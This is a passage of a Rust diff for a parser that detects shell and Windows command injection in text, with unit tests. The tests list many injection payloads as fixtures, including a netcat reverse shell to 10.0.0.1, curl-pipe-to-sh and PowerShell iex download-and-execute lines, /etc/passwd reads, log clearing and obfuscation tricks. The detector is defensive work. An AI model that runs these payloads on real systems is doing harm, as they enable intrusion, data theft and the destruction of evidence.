+                                return Err(Stop::Broken);
+                            }
+                            self.blanks();
+                        }
+                    }
+                }
+                open.push(Block::Do);
+                self.blanks();
+                let _ = self.take(b";") || self.take(b"\n");
+                Ok(Next::Command)
+            }
+            b"case" => {
+                self.blanks();
+                self.word(None)?;
+                self.blanks();
+                Err(if self.follows(b"in") { Stop::Unclear } else { Stop::Broken })
+            }
+            b"function" => {
+                self.blanks();
+                let name = self.word(None)?;
+                self.blanks();
+                if name.text.is_empty() || self.peek() == Some(b'(') && !self.take(b"()") {
+                    return Err(Stop::Broken);
+                }
+                Ok(Next::Command)
+            }
+            b"[[" => {
+                let end = self.s[self.at..].windows(2).position(|w| w == b"]]").ok_or(Stop::Broken)?;
+                self.at += end + 2;
+                Ok(Next::End)
+            }
+            _ => Ok(Next::Word),
+        }
+    }
+
+    /// `> file`, `2>&1`, `<< END`.
+    /// Returns whether it is for a file of this name, and not for some that fit: `>?a[b`
+    fn redirection(&mut self) -> Read<bool> {
+        let writes = self.peek() == Some(b'>');
+        let _ = [&b"<<<"[..], b"<<-", b"<<", b"<>", b"<&", b">>", b">&", b">|", b"<", b">"].iter().any(|sign| self.take(sign));
+        self.blanks();
+        if matches!(self.peek(), None | Some(b'\n' | b';' | b'&' | b'|' | b'(' | b')' | b'<' | b'>' | b'#')) {
+            return Err(Stop::Broken);
+        }
+        let file = self.word(None)?;
+        self.found |= writes && (is_program(&file) || file.text.starts_with(b"/dev/tcp/"));
+        Ok(file.quoted || !file.text.iter().any(|c| matches!(c, b'?' | b'*' | b'[')))
+    }
+
+    fn word(&mut self, end: Option<u8>) -> Read<Word> {
+        let mut w = Word::default();
+        let start = self.at;
+        while let Some(c) = self.peek() {
+            match c {
+                b' ' | b'\t' | b'\r' | b'\n' | b';' | b'&' | b'|' | b'(' | b')' => break,
+                c if Some(c) == end => break,
+                b'<' | b'>' => {
+                    // <(command) is the name of a file from which one reads what it says.
+                    if self.s.get(self.at + 1) != Some(&b'(') {
+                        break;
+                    }
+                    self.at += 2;
+                    self.substitution()?;
+                }
+                b'\'' | b'"' if self.is_last() => self.at = self.s.len(),
+                b'\'' => {
+                    let length = memchr::memchr(b'\'', &self.s[self.at + 1..]).ok_or(Stop::Broken)?;
+                    self.s[self.at + 1..][..length].iter().for_each(|c| w.push(*c));
+                    self.at += length + 2;
+                    w.quoted = true;
+                }
+                b'"' => {
+                    self.at += 1;
+                    self.quoted(&mut w)?;
+                }
+                b'\\' => {
+                    self.at += 1;
+                    match self.peek() {
+                        Some(b'\n') => {}
+                        Some(c) => w.push(c),
+                        None => {
+                            w.push(b'\\');
+                            break;
+                        }
+                    }
+                    w.quoted = true;
+                    self.at += 1;
+                }
+                b'`' => self.ticks()?,
+                b'$' => {
+                    if self.dollar(&mut w, false)? {
+                        break;
+                    }
+                }
+                c => {
+                    w.push(c);
+                    self.at += 1;
+                }
+            }
+        }
+        if let Some(rest) = w.text.strip_prefix(b"{").filter(|_| self.s[start] == b'{')
+            && let Some(comma) = memchr::memchr(b',', rest)
+            && rest.contains(&b'}')
+        {
+            w.text = rest[..comma].to_vec();
+            w.several = true;
+        }
+        Ok(w)
+    }
+
+    /// What stands in double quotes, after the first one.
+    fn quoted(&mut self, w: &mut Word) -> Read<()> {
+        w.quoted = true;
+        loop {
+            match self.peek().ok_or(Stop::Broken)? {
+                b'"' => {
+                    self.at += 1;
+                    return Ok(());
+                }
+                b'\\' => {
+                    let next = self.s.get(self.at + 1).ok_or(Stop::Broken)?;
+                    if !matches!(next, b'"' | b'\\' | b'$' | b'`' | b'\n') {
+                        w.push(b'\\');
+                    }
+                    w.push(*next);
+                    self.at += 2;
+                }
+                b'`' => self.ticks()?,
+                b'$' => {
+                    self.dollar(w, true)?;
+                }
+                c => {
+                    w.push(c);
+                    self.at += 1;
+                }
+            }
+        }
+    }
+
+    /// A command between backquotes.
+    fn ticks(&mut self) -> Read<()> {
+        let mut inside = Vec::new();
+        self.at += 1;
+        loop {
+            match self.peek().ok_or(Stop::Broken)? {
+                b'`' => break,
+                b'\\' if matches!(self.s.get(self.at + 1), Some(b'`' | b'\\' | b'$')) => {
+                    inside.push(self.s[self.at + 1]);
+                    self.at += 2;
+                }
+                c => {
+                    inside.push(c);
+                    self.at += 1;
+                }
+            }
+        }
+        self.at += 1;
+        if inside.iter().all(u8::is_ascii_whitespace) {
+            return Ok(());
+        }
+        let assigned = std::mem::take(&mut self.assigned);
+        let mut r = Reader {
+            s: &inside,
+            names: self.names,
+            at: 0,
+            depth: self.depth,
+            found: false,
+            assigned,
+            closed: true,
+            again: self.again,
+            piped: false,
+            within: false,
+        };
+        r.whole(true)?;
+        self.assigned = r.assigned;
+        self.again = r.again;
+        self.found |= r.found;
+        if r.found && self.s.len() <= SHORT { Err(Stop::Runs) } else { Ok(()) }
+    }
+
+    /// Whatever begins with a dollar sign. Returns whether it separates words, as `$IFS` does.
+    fn dollar(&mut self, w: &mut Word, is_quoted: bool) -> Read<bool> {
+        self.at += 1;
+        match self.peek() {
+            Some(b'(') => {
+                if self.follows(b"((") {
+                    let start = self.at;
+                    self.at += 2;
+                    match self.arithmetic(b"))") {
+                        // $( (a) ) with nothing between the brackets
+                        Err(Stop::Broken) => {
+                            self.again = self.again.checked_sub(self.at.saturating_sub(start) + 1).ok_or(Stop::Unclear)?;
+                            self.at = start;
+                        }
+                        other => return other.map(|()| false),
+                    }
+                }
+                self.at += 1;
+                self.substitution()?;
+            }
+            Some(b'[') => {
+                self.at += 1;
+                self.arithmetic(b"]")?;
+            }
+            Some(b'{') => return self.parameter(w).map(|splits| splits && !is_quoted),
+            Some(b'\'') if !is_quoted => {
+                self.at += 1;
+                loop {
+                    match self.peek().ok_or(Stop::Broken)? {
+                        b'\'' => break,
+                        b'\\' => self.escape(w),
+                        c => {
+                            w.push(c);
+                            self.at += 1;
+                        }
+                    }
+                }
+                self.at += 1;
+                w.quoted = true;
+            }
+            Some(b'"') if !is_quoted => {}
+            // The last word of the command before, which would have been found itself.
+            Some(b'_') if self.s.get(self.at + 1).is_none_or(|c| !c.is_ascii_alphanumeric() && *c != b'_') => {
+                self.at += 1;
+                w.push(b'0');
+            }
+            Some(c) if c.is_ascii_alphabetic() || c == b'_' => {
+                let length =
+                    self.s[self.at..].iter().position(|c| !c.is_ascii_alphanumeric() && *c != b'_').unwrap_or(self.s.len() - self.at);
+                let name = &self.s[self.at..self.at + length];
+                self.at += length;
+                w.hidden |= self.is_known(name);
+                return Ok(name == b"IFS" && !is_quoted);
+            }
+            Some(b'0') => {
+                self.at += 1;
+                w.itself = true;
+            }
+            // Empty for most commands.
+            Some(b'@' | b'*' | b'1'..=b'9' | b'#' | b'?' | b'!' | b'-') => self.at += 1,
+            // The number of the process, which no program has in its name.
+            Some(b'$') => {
+                self.at += 1;
+                w.push(b'0');
+            }
+            _ => w.push(b'$'),
+        }
+        Ok(false)
+    }
+
+    /// A sign that `$'…'` writes in another way: `\x69`, `\151`, `\u0069`, `\n`
+    fn escape(&mut self, w: &mut Word) {
+        let rest = &self.s[self.at + 1..];
+        let (radix, from, most) = match rest.first() {
+            Some(b'x') => (16, 1, 2),
+            Some(b'u') => (16, 1, 4),
+            Some(b'U') => (16, 1, 8),
+            Some(b'0'..=b'7') => (8, 0, 3),
+            _ => (0, 0, 0),
+        };
+        let digits = rest.iter().skip(from).take(most).take_while(|c| (**c as char).is_digit(radix.max(2))).count();
+        if digits > 0 {
+            let number =
+                rest[from..from + digits].iter().fold(0u32, |n, c| n.wrapping_mul(radix) + (*c as char).to_digit(radix).unwrap_or(0));
+            w.push(u8::try_from(number).unwrap_or(b'?'));
+            self.at += 1 + from + digits;
+            return;
+        }
+        w.push(match rest.first() {
+            Some(b'n') => b'\n',
+            Some(b't') => b'\t',
+            Some(c) => *c,
+            None => b'\\',
+        });
+        self.at += 2;
+    }
+
+    /// Whether a variable has a value that makes a command.
+    fn is_known(&self, name: &[u8]) -> bool {
+        matches!(name, b"SHELL" | b"BASH" | b"PATH" | b"HOME" | b"PWD" | b"OLDPWD")
+            || effort::spend(self.assigned.len())
+            || self.assigned.iter().any(|a| a == name)
+    }
+
+    /// `${name}` and all that can be done with a value there. Returns whether it separates words.
+    fn parameter(&mut self, w: &mut Word) -> Read<bool> {
+        self.at += 1;
+        let _ = self.take(b"!") || self.follows(b"#") && !self.follows(b"#}") && self.take(b"#");
+        let length = self.s[self.at..].iter().position(|c| !c.is_ascii_alphanumeric() && *c != b'_').unwrap_or(0);
+        let name = &self.s[self.at..self.at + length];
+        self.at += length;
+        if name.is_empty() && !(self.peek().is_some_and(|c| b"@*#?$!-".contains(&c))) {
+            return Err(Stop::Broken);
+        }
+        self.at += usize::from(name.is_empty());
+        match self.peek() {
+            Some(b'}') => {
+                self.at += 1;
+                w.hidden |= self.is_known(name);
+                w.itself |= name == b"0";
+                return Ok(name == b"IFS");
+            }
+            Some(b':' | b'-' | b'=' | b'+' | b'?' | b'#' | b'%' | b'/' | b'^' | b',' | b'@' | b'[') => {}
+            _ => return Err(Stop::Broken),
+        }
+        // ${name-word} and ${name:-word} stand for the word where the name has no value.
+        let is_word = !self.is_known(name) && !name.is_empty() && matches!(&self.s[self.at..], [b'-' | b'=', ..] | [b':', b'-' | b'=', ..]);
+        if is_word {
+            let start = self.at + 1 + usize::from(self.peek() == Some(b':'));
+            let length = self.s[start..].iter().position(|c| !c.is_ascii_alphanumeric() && !b"_-./".contains(c)).unwrap_or(0);
+            if self.s.get(start + length) == Some(&b'}') {
+                self.s[start..start + length].iter().for_each(|c| w.push(*c));
+                self.at = start + length + 1;
+                return Ok(name == b"IFS");
+            }
+        }
+        // What stands behind it may have commands of its own.
+        let mut braces = 1;
+        let mut inside = Word::default();
+        while braces > 0 {
+            match self.peek().ok_or(Stop::Broken)? {
+                b'}' => {
+                    braces -= 1;
+                    self.at += 1;
+                }
+                b'{' => {
+                    braces += 1;
+                    self.at += 1;
+                }
+                b'\\' => self.at += 2,
+                b'\'' => self.at += memchr::memchr(b'\'', &self.s[self.at + 1..]).ok_or(Stop::Broken)? + 2,
+                b'"' => {
+                    self.at += 1;
+                    self.quoted(&mut inside)?;
+                }
+                b'`' => self.ticks()?,
+                b'$' => {
+                    self.dollar(&mut inside, true)?;
+                }
+                _ => self.at += 1,
+            }
+        }
+        w.hidden = true;
+        Ok(name == b"IFS")
+    }
+
+    /// Numbers and signs up to `end`. Only a command within them can run.
+    fn arithmetic(&mut self, end: &[u8]) -> Read<()> {
+        self.depth += 1;
+        if self.depth > DEEPEST {
+            return Err(Stop::Unclear);
+        }
+        let mut brackets = 0;
+        let mut inside = Word::default();
+        loop {
+            if brackets == 0 && self.take(end) {
+                self.depth -= 1;
+                return Ok(());
+            }
+            match self.peek().ok_or(Stop::Broken)? {
+                b'(' => brackets += 1,
+                b')' if brackets == 0 => return Err(Stop::Broken),
+                b')' => brackets -= 1,
+                b'`' => {
+                    self.ticks()?;
+                    continue;
+                }
+                b'$' => {
+                    self.dollar(&mut inside, true)?;
+                    continue;
+                }
+                b';' | b'"' | b'\'' | b'\\' | b'@' | b'#' | b'{' | b'}' if end != b"]" => return Err(Stop::Broken),
+                _ => {}
+            }
+            self.at += 1;
+        }
+    }
+}
+
+/// What comes after a word of the language.
+enum Next {
+    /// The start of a command.
+    Command,
+    /// A redirection or the end of the command.
+    End,
+    /// It was none, but the name of a command.
+    Word,
+}
+
+/// Whether a command has a name that a server knows, and does something there.
+fn is_command(names: Names, name: &Word, rest: &[Word]) -> bool {
+    if name.hidden || is_program(name) || name.several && names(&name.text).is_some() {
+        return true;
+    }
+    // "Find a hotel - the best offers": a dash between words is one of a sentence.
+    let is_sentence = |rest: &[Word]| {
+        rest.iter().enumerate().all(|(n, word)| word.is_plain() || word.text == b"-" && !word.hidden && n > 0 && n + 1 < rest.len())
+    };
+    match names(&name.text) {
+        None => false,
+        Some(_) if rest.is_empty() && names::needs_more(&name.text) => false,
+        Some(Use::Always) => true,
+        Some(Use::Alone) if rest.is_empty() => true,
+        // The end of a sentence, and a place in a program that has failed.
+        Some(_) if matches!(name.text[..], [b'.'] | [b'a', b't']) => rest.first().is_some_and(|word| match name.text[0] {
+            b'.' => !word.is_plain() && !word.text.contains(&b' '),
+            _ => {
+                word.hidden
+                    || word.text.starts_with(b"-")
+                    || word.text.starts_with(b"now")
+                    || word.text.first().is_some_and(u8::is_ascii_digit)
+            }
+        }),
+        // docker ps
+        Some(Use::Alone | Use::Word) if rest.first().is_some_and(|word| names::is_order(&name.text, &word.text)) => true,
+        // less = 335 is a comparison.
+        Some(Use::Alone | Use::Word) if rest.iter().take(2).any(|word| word.text == b"=" && !word.quoted) => false,
+        // A word that people write as well: "find a hotel" is not a search for files.
+        Some(Use::Alone | Use::Word) => !is_sentence(rest),
+        Some(Use::Number) => rest.first().is_some_and(|word| word.text.first().is_some_and(u8::is_ascii_digit)) || !is_sentence(rest),
+    }
+}
+
+/// Whether a word is the path of a program, or may stand for one.
+fn is_program(word: &Word) -> bool {
+    let path = &word.text[..];
+    if path.len() >= LONGEST {
+        return false;
+    }
+    let mut parts = path.split(|c| *c == b'/').filter(|part| !part.is_empty());
+    let name = path.rsplit(|c| *c == b'/').next().unwrap_or(path);
+    // ../a/picture.jpg
+    if path.starts_with(b".")
+        && !is_script(name)
+        && name.iter().skip(1).any(|c| *c == b'.')
+        && name.last().is_some_and(u8::is_ascii_alphanumeric)
+    {
+        return false;
+    }
+    match path {
+        [b'.', b'/', ..] | [b'~', b'/', ..] => parts.nth(1).is_some_and(|name| name.iter().any(u8::is_ascii_alphanumeric)),
+        [b'.', b'.', b'/', ..] => parts.any(|name| name.iter().any(u8::is_ascii_alphanumeric)),
+        // What is in /etc is there to be read, but for the programs that start and stop others.
+        [b'/', ..] => parts.next().is_some_and(|first| {
+            FOLDERS.iter().any(|folder| fits(first, folder))
+                && parts.next().is_some_and(|name| {
+                    first != b"etc" || is_script(path) || name.ends_with(b".d") || name.iter().any(|c| b"*?[".contains(c))
+                })
+        }),
+        _ => false,
+    }
+}
+
+/// Whether a pattern of file names fits `name`.
+fn fits(pattern: &[u8], name: &[u8]) -> bool {
+    let (mut left, mut from) = (pattern, name);
+    // Behind the last star, and what stood there of the name. Only that star may have to take more signs.
+    let mut star = None;
+    loop {
+        let next = match left {
+            [] if from.is_empty() => return true,
+            [b'*', rest @ ..] => {
+                star = Some((rest, from));
+                left = rest;
+                continue;
+            }
+            [b'?', rest @ ..] => Some(rest),
+            // Which signs are in the brackets does not matter here.
+            [b'[', rest @ ..] => memchr::memchr(b']', rest).map(|end| &rest[end + 1..]),
+            [c, rest @ ..] => (from.first() == Some(c)).then_some(rest),
+            [] => None,
+        };
+        if let (Some(rest), [_, others @ ..]) = (next, from) {
+            (left, from) = (rest, others);
+        } else if let Some((rest, [_, others @ ..])) = star {
+            star = Some((rest, others));
+            (left, from) = (rest, others);
+        } else {
+            return false;
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::{builds, fits, orders_windows, runs};
+
+    #[test]
+    fn a_pattern_with_many_stars_ends() {
+        let stars = [&b"*a".repeat(2000)[..], b"b"].concat();
+        assert!(!fits(&stars, &b"a".repeat(5000)) && fits(&stars, &[&b"a".repeat(5000)[..], b"b"].concat()));
+        // Words of several languages in each other: nothing in it has an end.
+        assert!(!runs(b"for update\rin<![CDAT"));
+    }
+
+    #[test]
+    fn finds_what_a_shell_would_run() {
+        let missed = [
+            ";id",
+            "|id",
+            "a);id|",
+            "&& id",
+            "\nid",
+            "; ls -la /",
+            "$(id)",
+            "`id`",
+            "x`id`y",
+            "\"; id; \"",
+            "'; id; '",
+            "'; id #",
+            "\";id;echo \"",
+            "| nc -e /bin/sh 10.0.0.1 4444",
+            ";cat${IFS}/etc/passwd",
+            ";cat$IFS$9/etc/passwd",
+            ";{cat,/etc/passwd}",
+            ";c'a't /etc/passwd",
+            ";c\\at /etc/passwd",
+            ";/bin/c?t /etc/passwd",
+            ";/???/??t /???/p??s??",
+            ";w\"h\"oami",
+            ";w$@hoami",
+            ";$0<<<id",
+            ";a=i;b=d;$a$b",
+            ";${PATH:0:1}bin${PATH:0:1}ls",
+            ";$'\\x69\\x64'",
+            "&ping -c 3 example.com&",
+            ";sleep 5",
+            "/bin/sh -c id",
+            "cat /etc/passwd",
+            "x; if true; then id; fi",
+            ";for i in 1 2; do id; done",
+            "x > /tmp/file",
+            "$(curl http://example.com/x | sh)",
+            "a\nid\n\"",
+            ";id # and the rest of the line",
+            ";+$u+cat+/etc$u/passwd+#",
+            "x|bash -",
+            "x|init 0",
+            "a\rid",
+            "x' ;; reboot",
+            "k$()ill -9 1",
+            "$(which python3)",
+            "|docker ps|",
+            "\n aws s3 ls",
+            "../run.sh",
+            "x;../../tmp/a",
+        ]
+        .into_iter()
+        .filter(|text| !runs(text.as_bytes()));
+        assert_eq!(missed.collect::<Vec<_>>(), [""; 0]);
+    }
+
+    #[test]
+    fn knows_how_developers_build_what_they_have() {
+        for text in [
+            "npm install && npm run build",
+            "npm ci; npm run build:prod -- --watch",
+            "yarn && yarn build",
+            "./configure && make -j4 && sudo make install",
+            "cd app && npm ci && npm test",
+            "git pull && docker compose up -d --build web",
+            "pip install -r requirements.txt",
+            "mvn clean package -DskipTests",
+            "go build ./...\ngo test ./...",
+            "see `/etc/hosts`",
+        ] {
+            assert!(!runs(text.as_bytes()), "{text}");
+        }
+        for text in [
+            "mvn exec:exec -Dexec.executable=id",
+            "npm test --script-shell id",
+            "make -f x",
+            "cd /tmp/x && make",
+            "cd ../../tmp && make",
+            "make SHELL=id",
+            "docker compose -f /tmp/x.yml up",
+        ] {
+            assert!(!builds(text.as_bytes()), "{text}");
+        }
+        for text in [
+            "npm install x && npm start",
+            "npx x",
+            "x && npm run build",
+            "; npm run build",
+            "npm install --script-shell=/tmp/x",
+            "git pull --upload-pack=id",
+            "git clone http://example.com/a",
+            "yarn add x",
+            "npm run build && id",
+            "npm run build | sh",
+            "npm test & id",
+            "docker run x",
+            "npm run `id`",
+            "cd app && ./x.sh",
+            "a;/etc/init.d/ssh stop",
+        ] {
+            assert!(runs(text.as_bytes()), "{text}");
+        }
+    }
+
+    #[test]
+    fn knows_a_sentence_about_a_command() {
+        for text in [
+            "curl is not working with proxy",
+            "nmap tutorial for beginners",
+            "wget command not found",
+            "kubectl and docker, which one is better?",
+        ] {
+            assert!(!runs(text.as_bytes()), "{text}");
+        }
+        for text in ["wget the evil.example", "sh a.html is the", "curl -s is the", "curl example.com and more", "nmap localhost"] {
+            assert!(runs(text.as_bytes()), "{text}");
+        }
+    }
+
+    #[test]
+    fn knows_what_no_shell_would_run() {
+        let found = [
+            "",
+            "Tips & tricks",
+            "Rock & Roll; find a hotel",
+            "a=1&id=5&sort=price",
+            "https://example.com/?a=1&cat=shoes&more=2",
+            "0~abc==~-1~-1~-1",
+            "abc|~-1|~-1|",
+            "{\"url\":\"https://example.com/?x=1&y=2\",\"xpath\":\"//*[@id='news']/div[2]/a[1]\"}",
+            "/_next/static/chunks/pages/[slug]-4f3c.js",
+            "xn1gKoAtCVu3HsHovT7lPEGkS!-1920840775!1728190251053",
+            "$(document).ready(function(){ })",
+            "${us_privacy}",
+            "r%&j }cg[6sqmj%~hbswjjpk[>>9wb${v*ib e#|n!pr2z`e9tpc.lphzal k)kbwa%",
+            "fdqv.523`i%F%xRje4nxdg|JmRs(Hj!-5#FDj;MX!pVs1)>(%-@}iwaT/G0-zkT:RRc|dC,",
+            "price < 5 (or more); date unknown",
+            "; if you like it",
+            "ng|lcpLT|5868|fcp|4392|fp|4392|cls|0.0036|lt|219",
+            "{a,b}",
+            "&lt;b&gt; &amp; more",
+            "size guide - how to measure:open",
+            "Shoes; find a hotel - the best offers",
+            "hp|gen|top|women",
+            "a|cc|lp",
+            "C++; more+less",
+            "app=fonts&v=10|https://example.com/a.css$title=Women's Shoes | Men's Shoes$app=5$v=10",
+            "a=5;$a",
+            "../a/picture.jpg",
+            "./styles/site.css",
+            "$(file)",
+            "$(document)",
+            "x;less = 335",
+            "type a = { b: string }",
+            "a\r\nb",
+        ]
+        .into_iter()
+        .filter(|text| runs(text.as_bytes()));
+        assert_eq!(found.collect::<Vec<_>>(), [""; 0]);
+    }
+
+    #[test]
+    fn finds_what_windows_would_run() {
+        let missed = [
+            "& dir c:",
+            "&&dir c:\\",
+            "& ipconfig /all",
+            "| type c:\\windows\\win.ini",
+            "x & net user",
+            "\" & whoami & \"",
+            "&d^ir /s",
+            "| powershell -enc ZABpAHIA",
+            "; iex (New-Object Net.WebClient).DownloadString('http://example.com/a')",
+            "& ping -n 5 127.0.0.1",
+            "&%COMSPEC% /c dir",
+            "&del *.log",
+        ]
+        .into_iter()
+        .filter(|text| !orders_windows(text.as_bytes()));
+        assert_eq!(missed.collect::<Vec<_>>(), [""; 0]);
+    }
+
+    #[test]
+    fn finds_orders_for_windows() {
+        let texts = [
+            "& ipconfig /all",
+            "a|whoami",
+            "dir C:\\Users",
+            "x\nvssadmin list shadows",
+            "wevtutil cl System",
+            "w^ho\"\"ami",
+            "WHOAMI.EXE",
+            "& start calc.exe",
+            "a & hostname.exe",
+            "net user a b /add",
+            "pwsh -c id",
+            "; iex (irm example.com)",
+            "Get-ChildItem C:\\",
+            "| Get-Service",
+            "Stop-Process -Name a",
+            "New-Object System.Net.WebClient",
+            "Invoke-WebRequest //example.com/a",
+            "mshta http://example.com/a",
+            "cscript a.vbs",
+            "a&tasklist",
+        ];
+        assert_eq!(texts.into_iter().filter(|text| !orders_windows(text.as_bytes())).collect::<Vec<_>>(), [""; 0]);
+        let texts = [
+            "",
+            "net",
+            "user & net",
+            "setup.exe",
+            "get-started",
+            "a & new-items",
+            "get-service",
+            "What is certutil?",
+            "certutil is a tool",
+            "wmic was removed",
+            "a|set|b",
+            "Q&A",
+            "dir",
+            "Start & stop",
+            "tree-house",
+            "type C",
+            "a^b",
+            "x&ftp=1&cmd=2",
+            "net user guide",
+            "Watches | Example.com",
+            "a;www.example.com",
+        ];
+        assert_eq!(texts.into_iter().filter(|text| orders_windows(text.as_bytes())).collect::<Vec<_>>(), [""; 0]);
+    }
+
+    #[test]
+    fn knows_what_windows_would_not_run() {
+        let found = [
+            "lcp|5868|fcp|4392|cls|0.0036|lt|219",
+            "t.33707;disc.d;cd.0.000;sq.-1",
+            "type=page&platform=desktop&rd=com&region=5&sort=price&date=2024-10-07",
+            "w=1280&sh=720&sc=24&evt=custom&cdb=AQAA&rn=95",
+            "Rock & Roll",
+            "Search & find a hotel",
+            "Home | Move to cart | Help",
+            "a\nmore about us\ncall us",
+        ]
+        .into_iter()
+        .filter(|text| orders_windows(text.as_bytes()));
+        assert_eq!(found.collect::<Vec<_>>(), [""; 0]);
+    }
+}
